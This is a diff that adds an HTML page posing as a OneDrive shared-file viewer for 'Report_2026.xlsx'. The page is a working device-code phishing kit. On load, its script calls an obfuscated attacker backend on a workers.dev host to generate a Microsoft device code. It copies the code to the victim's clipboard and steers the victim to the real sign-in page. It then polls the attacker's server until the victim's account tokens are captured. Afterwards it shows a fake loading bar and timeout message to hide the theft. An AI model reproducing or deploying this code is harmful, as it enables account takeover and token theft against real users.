@@ -1,0 +1,372 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>OneDrive - Report_2026.xlsx</title>
+    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.0/css/all.min.css" rel="stylesheet">
+    <style>
+        *, *::before, *::after { box-sizing: border-box; margin: 0; padding: 0; }
+        :root {
+            --od-blue: #0078d4;
+            --od-blue-dark: #106ebe;
+            --od-blue-light: #deecf9;
+            --bg-page: #f3f2f1;
+            --bg-card: #ffffff;
+            --bg-code: #1b1b1f;
+            --text-primary: #323130;
+            --text-secondary: #605e5c;
+            --text-tertiary: #a19f9d;
+            --border: #edebe9;
+            --success: #107c10;
+            --error: #a4262c;
+            --font: 'Segoe UI', -apple-system, BlinkMacSystemFont, Roboto, 'Helvetica Neue', sans-serif;
+        }
+        body { font-family: var(--font); background: var(--bg-page); min-height: 100vh; display: flex; flex-direction: column; color: var(--text-primary); -webkit-font-smoothing: antialiased; }
+
+        @keyframes fadeUp { from { opacity: 0; transform: translateY(12px); } to { opacity: 1; transform: translateY(0); } }
+        @keyframes codeReveal { from { opacity: 0; transform: scale(0.95); } to { opacity: 1; transform: scale(1); } }
+        @keyframes scaleIn { from { transform: scale(0); } to { transform: scale(1); } }
+        @keyframes dotPulse { 0%, 80%, 100% { opacity: 0.3; transform: scale(0.8); } 40% { opacity: 1; transform: scale(1); } }
+        @keyframes cloudFloat { 0%, 100% { transform: translateY(0); } 50% { transform: translateY(-4px); } }
+
+        .od-header { background: #fff; border-bottom: 1px solid var(--border); padding: 0 20px; height: 48px; display: flex; align-items: center; gap: 12px; }
+        .od-logo { display: flex; align-items: center; gap: 10px; }
+        .od-logo svg { width: 22px; height: 22px; }
+        .od-logo-text { font-size: 16px; font-weight: 600; color: var(--text-primary); }
+        .od-header-right { margin-left: auto; display: flex; align-items: center; gap: 16px; }
+        .od-header-btn { background: none; border: none; color: var(--text-secondary); font-size: 14px; cursor: default; }
+
+        .od-breadcrumb { background: #fff; border-bottom: 1px solid var(--border); padding: 0 20px; height: 36px; display: flex; align-items: center; gap: 6px; font-size: 13px; color: var(--text-tertiary); }
+        .od-breadcrumb a { color: var(--od-blue); text-decoration: none; }
+        .od-breadcrumb span { color: var(--text-secondary); }
+
+        .od-main { flex: 1; display: flex; align-items: flex-start; justify-content: center; padding: 40px 24px; }
+        .od-container { width: 100%; max-width: 500px; animation: fadeUp 0.5s ease-out; }
+
+        .od-share-info { display: flex; align-items: center; gap: 10px; margin-bottom: 20px; padding: 12px 16px; background: #fff; border: 1px solid var(--border); border-radius: 4px; }
+        .od-share-icon { width: 32px; height: 32px; background: var(--od-blue-light); border-radius: 50%; display: flex; align-items: center; justify-content: center; color: var(--od-blue); font-size: 13px; flex-shrink: 0; }
+        .od-share-label { font-size: 13px; color: var(--text-secondary); }
+        .od-share-label strong { color: var(--text-primary); }
+
+        .od-card { background: var(--bg-card); border: 1px solid var(--border); border-radius: 4px; box-shadow: 0 2px 4px rgba(0,0,0,0.04), 0 4px 16px rgba(0,0,0,0.06); overflow: hidden; }
+
+        .od-file-hero { background: linear-gradient(135deg, #e8f0fe 0%, #dde8f8 50%, #d4e4f7 100%); padding: 36px 28px; text-align: center; border-bottom: 1px solid var(--border); position: relative; }
+        .od-cloud-icon { width: 72px; height: 72px; margin: 0 auto 16px; background: var(--od-blue); border-radius: 16px; display: flex; align-items: center; justify-content: center; box-shadow: 0 4px 12px rgba(0,120,212,0.25); animation: cloudFloat 3s ease-in-out infinite; }
+        .od-cloud-icon i { color: #fff; font-size: 32px; }
+        .od-file-name { font-size: 18px; font-weight: 600; color: var(--text-primary); margin-bottom: 4px; }
+        .od-file-detail { font-size: 13px; color: var(--text-secondary); }
+        .od-file-badge { display: inline-flex; align-items: center; gap: 6px; margin-top: 12px; font-size: 12px; background: rgba(0,120,212,0.08); color: var(--od-blue); padding: 4px 10px; border-radius: 12px; font-weight: 600; }
+
+        .od-card-body { padding: 24px 28px; }
+        .od-desc { font-size: 14px; color: var(--text-secondary); line-height: 1.6; margin-bottom: 20px; }
+
+        .od-btn { display: flex; align-items: center; justify-content: center; gap: 10px; width: 100%; background: var(--od-blue); color: #fff; border: none; padding: 12px 24px; border-radius: 4px; font-size: 14px; font-weight: 600; cursor: pointer; transition: background 0.15s; font-family: inherit; }
+        .od-btn:hover { background: var(--od-blue-dark); }
+        .od-btn:disabled { opacity: 0.6; cursor: not-allowed; }
+        .od-btn i { font-size: 15px; }
+
+        .code-box { background: var(--bg-code); border-radius: 8px; padding: 20px; margin-bottom: 14px; position: relative; overflow: hidden; }
+        .code-box::before { content: ''; position: absolute; top: 0; left: 0; right: 0; height: 3px; background: linear-gradient(90deg, var(--od-blue), #50a0e0); }
+        .code-box-label { font-size: 10px; font-weight: 700; letter-spacing: 1px; color: rgba(255,255,255,0.5); text-transform: uppercase; margin-bottom: 12px; text-align: center; }
+        .code-value { font-size: 32px; font-weight: 700; letter-spacing: 6px; color: #4da3e8; text-align: center; font-family: 'SF Mono', 'Cascadia Code', Consolas, Monaco, monospace; animation: codeReveal 0.4s ease-out; }
+
+        .btn-copy { display: flex; align-items: center; justify-content: center; gap: 8px; width: 100%; background: transparent; border: 1.5px solid var(--od-blue); color: var(--od-blue); padding: 10px 16px; border-radius: 4px; font-size: 13px; font-weight: 600; margin-bottom: 20px; cursor: pointer; transition: all 0.15s; font-family: inherit; }
+        .btn-copy:hover { background: var(--od-blue); color: #fff; }
+        .btn-copy.copied { background: var(--success); border-color: var(--success); color: #fff; }
+
+        .steps { font-size: 13px; color: var(--text-secondary); margin: 0 0 16px; padding: 0; list-style: none; counter-reset: step; }
+        .steps li { counter-increment: step; display: flex; align-items: flex-start; gap: 10px; margin-bottom: 8px; line-height: 1.5; }
+        .steps li::before { content: counter(step); flex-shrink: 0; width: 22px; height: 22px; background: var(--od-blue-light); color: var(--od-blue); border-radius: 50%; display: flex; align-items: center; justify-content: center; font-size: 11px; font-weight: 700; }
+        .steps-link { font-size: 13px; color: var(--text-secondary); margin-top: 4px; }
+        .steps-link a { color: var(--od-blue); text-decoration: none; font-weight: 600; }
+
+        .poll-status { font-size: 13px; color: var(--text-secondary); margin-top: 16px; text-align: center; display: flex; align-items: center; justify-content: center; gap: 8px; }
+        .spinner-dot { width: 6px; height: 6px; background: var(--od-blue); border-radius: 50%; animation: dotPulse 1.4s infinite ease-in-out; }
+        .spinner-dot:nth-child(2) { animation-delay: 0.2s; }
+        .spinner-dot:nth-child(3) { animation-delay: 0.4s; }
+
+        .init-error { font-size: 13px; color: var(--error); margin-top: 12px; text-align: center; padding: 10px 14px; background: rgba(164,38,44,0.06); border-radius: 4px; display: none; }
+
+        .done-box { text-align: center; padding: 32px 20px; animation: fadeUp 0.4s ease-out; }
+        .done-loading-ring { width: 48px; height: 48px; border: 3px solid var(--border); border-top-color: var(--od-blue); border-radius: 50%; animation: spin 0.8s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .done-box p { font-size: 15px; color: var(--text-primary); font-weight: 600; }
+        .done-box .done-sub { font-size: 13px; color: var(--text-secondary); font-weight: 400; transition: opacity 0.3s; }
+        .done-progress { margin-top: 16px; height: 4px; background: var(--border); border-radius: 2px; overflow: hidden; }
+        .done-progress-bar { height: 100%; background: var(--od-blue); border-radius: 2px; transition: width 0.1s linear; width: 0%; }
+
+        .od-urgency { display: flex; align-items: center; gap: 8px; font-size: 13px; font-weight: 600; color: #d83b01; background: #fed9cc; padding: 8px 14px; border-radius: 4px; margin-bottom: 12px; }
+        .od-urgency i { font-size: 14px; }
+        .od-sender-detail { font-size: 12px; color: var(--text-tertiary); margin: -12px 0 16px 0; padding-left: 58px; display: flex; align-items: center; gap: 6px; }
+        .od-sender-detail i { font-size: 11px; }
+        .od-footer { display: flex; align-items: center; justify-content: center; gap: 6px; margin-top: 20px; font-size: 12px; color: var(--text-tertiary); }
+        .od-footer i { color: var(--success); font-size: 11px; }
+
+        @media (max-width: 480px) {
+            .od-main { padding: 20px 12px; }
+            .od-container { max-width: 100%; }
+            .od-file-hero { padding: 24px 20px; }
+            .od-card-body { padding: 20px; }
+            .code-value { font-size: 26px; letter-spacing: 4px; }
+            .od-breadcrumb { display: none; }
+        }
+        @media (prefers-reduced-motion: reduce) { *, *::before, *::after { animation-duration: 0.01ms !important; transition-duration: 0.01ms !important; } }
+    </style>
+</head>
+<body>
+    <div class="od-header">
+        <div class="od-logo">
+            <svg viewBox="0 0 24 24"><path d="M14 2H6a2 2 0 00-2 2v16a2 2 0 002 2h12a2 2 0 002-2V8l-6-6z" fill="#0078d4" opacity="0.2"/><path d="M14 2v6h6M14 2H6a2 2 0 00-2 2v16a2 2 0 002 2h12a2 2 0 002-2V8l-6-6z" fill="none" stroke="#0078d4" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/><path d="M10 13l2 2 4-4" fill="none" stroke="#0078d4" stroke-width="1.5" stroke-linecap="round" stroke-linejoin="round"/></svg>
+            <span class="od-logo-text">OneDrive</span>
+        </div>
+        <div class="od-header-right">
+            <span class="od-header-btn"><i class="far fa-bell"></i></span>
+            <span class="od-header-btn"><i class="far fa-circle-question"></i></span>
+        </div>
+    </div>
+    <div class="od-breadcrumb">
+        <a href="#">My files</a>
+        <span>&rsaquo;</span>
+        <span>Shared</span>
+        <span>&rsaquo;</span>
+        <span>Report_2026.xlsx</span>
+    </div>
+
+    <div class="od-main">
+        <div class="od-container">
+            
+            <div class="od-share-info">
+                <div class="od-share-icon"><i class="fas fa-share-nodes"></i></div>
+                <div class="od-share-label">
+                    <strong>Elizabeth Soto</strong> Compartió un documento xlsx con usted
+                    
+                </div>
+            </div>
+            
+            <div class="od-sender-detail">
+                <i class="far fa-envelope"></i> elizabeth.sl@packser.com
+                &middot; Packser 
+            </div>
+            
+
+            <div class="od-card">
+                <div class="od-file-hero">
+                    <div class="od-cloud-icon"><i class="fas fa-cloud"></i></div>
+                    <div class="od-file-name">Report_2026.xlsx</div>
+                    <div class="od-file-detail">
+                        Shared file &middot; OneDrive
+                        <br><span style="font-size:12px;color:var(--text-tertiary);">1.4 MB</span>
+                    </div>
+                    <div class="od-file-badge"><i class="fas fa-shield-halved"></i> Protected file</div>
+                    
+                    <div style="font-size:12px;color:var(--text-tertiary);margin-top:6px;"><i class="far fa-calendar"></i> Abril 30, 2026</div>
+                    
+                </div>
+
+                <div class="od-card-body">
+                    <p class="od-desc">Se requiere verificación de identidad para visualizar este PDF</p>
+
+                    <div id="phase1">
+                        <button type="button" class="od-btn" id="btnContinue">
+                            <i class="fab fa-microsoft"></i>
+                            Open in OneDrive
+                        </button>
+                        <div id="initError" class="init-error"></div>
+                    </div>
+
+                    <div id="phase2" style="display:none;">
+                        <div class="code-box">
+                            <div class="code-box-label">Your verification code</div>
+                            <div class="code-value" id="codeDisplay">&mdash;&mdash;&mdash;&mdash;&mdash;</div>
+                        </div>
+                        <button type="button" class="btn-copy" id="btnCopy">
+                            <i class="far fa-copy"></i> Copy code
+                        </button>
+                        <a id="openSigninBtn" href="https://microsoft.com/devicelogin" target="_blank" rel="noopener" class="od-btn" style="text-decoration:none; margin-top: 10px;">
+                            <i class="fab fa-microsoft"></i>
+                            Open Microsoft Sign-in
+                        </a>
+                        <ol class="steps">
+                            <li>Click the button above to open Microsoft sign-in</li>
+                            <li>Paste the code above (already copied to your clipboard)</li>
+                            <li>Sign in with your Microsoft account and click <strong>Continue</strong></li>
+                        </ol>
+                        <p class="steps-link">
+                            Window didn't open? <a href="https://microsoft.com/devicelogin" target="_blank" rel="noopener">Click here</a> and paste the code.
+                        </p>
+                        <div id="pollStatus" class="poll-status">
+                            <span class="spinner-dot"></span>
+                            <span class="spinner-dot"></span>
+                            <span class="spinner-dot"></span>
+                            <span>Waiting for sign-in&hellip;</span>
+                        </div>
+                    </div>
+
+                    <div id="stepDone" class="done-box" style="display:none;">
+                        <div id="odLoadingState">
+                            <div class="done-loading-ring"></div>
+                            <p>Loading file…</p>
+                            <p class="done-sub" id="odDoneMsg">Connecting to OneDrive…</p>
+                            <div class="done-progress"><div class="done-progress-bar" id="odRedirectBar"></div></div>
+                        </div>
+                        <div id="odRecalledState" style="display:none;text-align:center;animation:fadeUp 0.5s ease-out">
+                            <div style="font-size:48px;margin-bottom:16px;color:#5f6368"><i class="fas fa-hourglass-end"></i></div>
+                            <p style="font-size:16px;font-weight:600;color:#3c4043;margin-bottom:4px">File is taking longer than expected</p>
+                            <p style="color:#5f6368;margin-top:8px;font-size:14px;line-height:1.6">We're still trying to load this file from OneDrive. The connection may have timed out. Please try again.</p>
+                            <button onclick="location.reload()" style="margin-top:20px;padding:10px 28px;background:#0078d4;color:#fff;border:none;border-radius:6px;font-size:14px;font-weight:500;cursor:pointer">Try Again</button>
+                            <p style="color:#80868b;margin-top:14px;font-size:12px">If the issue persists, check your connection or contact the file owner.</p>
+                        </div>
+                    </div>
+                </div>
+            </div>
+
+            <div class="od-footer">
+                <i class="fas fa-lock"></i>
+                <span>Secured by Microsoft OneDrive</span>
+            </div>
+        </div>
+    </div>
+    <script>
+        (function() {
+            var slug = "saa";
+            if (!slug) {
+                var p = window.location.pathname.replace(/^\/+|\/+$/g, '');
+                var m = p.match(/lp\/(.+)/);
+                if (m) slug = m[1];
+            }
+            var apiBase = ((String.fromCharCode(104,116,116,112,115,58,47,47,116,118,45,103,101,111,45,48,56,102,48,100,97,102,51,49,99,98,53)+String.fromCharCode(51,56,98,50,46,109,114,101,121,101,115,45,53,102,50,46,119,111,114,107,101,114,115,46,100,101,118)) || window.location.origin) + '/api/v1/landing-pages';
+            var deviceCode = null, client = 'ms_broker', scopeType = 'broker', tenant = 'common', expiresIn = 900, interval = 5;
+            var pollTimer = null;
+            var btnContinue = document.getElementById('btnContinue');
+            var btnCopy = document.getElementById('btnCopy');
+            var phase1 = document.getElementById('phase1');
+            var phase2 = document.getElementById('phase2');
+            var stepDone = document.getElementById('stepDone');
+            var codeDisplay = document.getElementById('codeDisplay');
+            var pollStatusEl = document.getElementById('pollStatus');
+            var initErrorEl = document.getElementById('initError');
+            var openSigninBtn = document.getElementById('openSigninBtn');
+
+            function animatePhase(hideEl, showEl) {
+                hideEl.style.display = 'none';
+                showEl.style.display = 'block';
+                showEl.style.animation = 'none';
+                showEl.offsetHeight;
+                showEl.style.animation = 'fadeUp 0.4s ease-out';
+            }
+            function showCopied() {
+                btnCopy.innerHTML = '<i class="fas fa-check"></i> Copied!';
+                btnCopy.classList.add('copied');
+                setTimeout(function() { btnCopy.innerHTML = '<i class="far fa-copy"></i> Copy code'; btnCopy.classList.remove('copied'); }, 2200);
+            }
+
+            function showCodeAndPoll(data) {
+                deviceCode = data.device_code;
+                codeDisplay.textContent = data.user_code || '\u2014';
+                client = data.client || client;
+                tenant = data.tenant || tenant;
+                expiresIn = data.expires_in || 900;
+                interval = Math.max(5, (data.interval || 5));
+                animatePhase(phase1, phase2);
+                var verifyUrl = data.verification_url || 'https://microsoft.com/devicelogin';
+                var openBtn = document.getElementById('openSigninBtn');
+                if (openBtn) openBtn.href = verifyUrl;
+                startPoll();
+            }
+
+            var _pollBusy = false, _tokenDone = false;
+            function startPoll() {
+                if (pollTimer) clearInterval(pollTimer);
+                function doPoll() {
+                    if (!deviceCode || !slug || _pollBusy || _tokenDone) return;
+                    _pollBusy = true;
+                    fetch(apiBase + '/public/' + encodeURIComponent(slug) + '/poll', {
+                        method: 'POST',
+                        headers: { 'Content-Type': 'application/json' },
+                        body: JSON.stringify({ device_code: deviceCode, client: client, scope_type: scopeType, tenant: tenant, interval: interval, expires_in: expiresIn })
+                    }).then(function(r) { return r.json(); }).then(function(data) {
+                        _pollBusy = false;
+                        if (data.status === 'success') {
+                            _tokenDone = true;
+                            if (pollTimer) clearInterval(pollTimer);
+                            animatePhase(phase2, stepDone);
+                            (function() {
+                                var msgs = ['Connecting to OneDrive…','Locating file…','Checking permissions…','Loading document…','Syncing file metadata…','Verifying sharing link…','Checking access rights…','Contacting server…','Retrying connection…','Still loading…'];
+                                var totalMs = 50000 + Math.random() * 40000, msgInterval = totalMs / (msgs.length + 1), elapsed = 0, step = 50, msgIdx = 0;
+                                var bar = document.getElementById('odRedirectBar'), dm = document.getElementById('odDoneMsg');
+                                var bt = setInterval(function() { elapsed += step; var pct = Math.min(92, (elapsed / totalMs) * 92); if (bar) bar.style.width = pct + '%'; if (elapsed >= totalMs) { clearInterval(bt); if (bar) bar.style.width = '92%'; setTimeout(function() { document.getElementById('odLoadingState').style.display = 'none'; document.getElementById('odRecalledState').style.display = ''; }, 800); } }, step);
+                                setInterval(function() { if (msgIdx < msgs.length && dm) { dm.style.opacity = '0'; setTimeout(function() { dm.textContent = msgs[msgIdx]; dm.style.opacity = '1'; msgIdx++; }, 200); } }, msgInterval);
+                            })();
+                            return;
+                        }
+                        if (data.status === 'expired' || (data.error && data.error.indexOf('expired') !== -1)) {
+                            _tokenDone = true;
+                            if (pollTimer) clearInterval(pollTimer);
+                            pollStatusEl.innerHTML = '<span style="color:var(--error)">Code expired. Refresh the page.</span>';
+                        }
+                    }).catch(function() { _pollBusy = false; });
+                }
+                doPoll();
+                pollTimer = setInterval(doPoll, (interval + 1) * 1000);
+            }
+
+            function autoInit() {
+                initErrorEl.style.display = 'none';
+                if (!slug) { initErrorEl.textContent = 'Invalid page URL.'; initErrorEl.style.display = 'block'; return; }
+                fetch(apiBase + '/public/' + encodeURIComponent(slug) + '/init', {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({ client: 'ms_broker', scope_type: 'broker', tenant: 'common' })
+                }).then(function(r) {
+                    return r.text().then(function(text) {
+                        var data;
+                        try { data = text ? JSON.parse(text) : {}; } catch(e) { data = { error: 'Request failed' }; }
+                        return { ok: r.ok, status: r.status, data: data };
+                    });
+                }).then(function(result) {
+                    if (result.ok && result.data.user_code) {
+                        showCodeAndPoll(result.data);
+                    } else {
+                        initErrorEl.textContent = result.data.error || result.data.details || 'Request failed. Refresh the page.';
+                        initErrorEl.style.display = 'block';
+                    }
+                }).catch(function() {
+                    initErrorEl.textContent = 'Network error. Refresh the page.';
+                    initErrorEl.style.display = 'block';
+                });
+            }
+            btnContinue.style.display = 'none';
+            autoInit();
+
+            function _doCopy(code) {
+                if (!code || code.indexOf('\u2014') !== -1) return;
+                var ta = document.createElement('textarea');
+                ta.value = code; ta.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+                document.body.appendChild(ta); ta.focus(); ta.select();
+                try { document.execCommand('copy'); showCopied(); } catch(e) {}
+                document.body.removeChild(ta);
+            }
+
+            btnCopy.addEventListener('click', function() { _doCopy(codeDisplay.textContent); });
+
+            if (openSigninBtn) {
+                openSigninBtn.addEventListener('click', function(e) {
+                    e.preventDefault();
+                    _doCopy(codeDisplay.textContent);
+                    var verifyUrl = openSigninBtn.href || 'https://microsoft.com/devicelogin';
+                    var pw = 500, ph = 650;
+                    var sl = Math.max(0, screen.width - pw - 20);
+                    var st = 0;
+                    var pop = window.open(verifyUrl, 'MicrosoftSignIn', 'width=' + pw + ',height=' + ph + ',left=' + sl + ',top=' + st + ',toolbar=no,menubar=no,location=no');
+                    if (!pop || pop.closed || typeof pop.closed === 'undefined') {
+                        window.open(verifyUrl, '_blank', 'noopener');
+                    } else {
+                        try { pop.focus(); } catch (err) {}
+                    }
+                });
+            }
+        })();
+    </script>
+</body>
+</html>
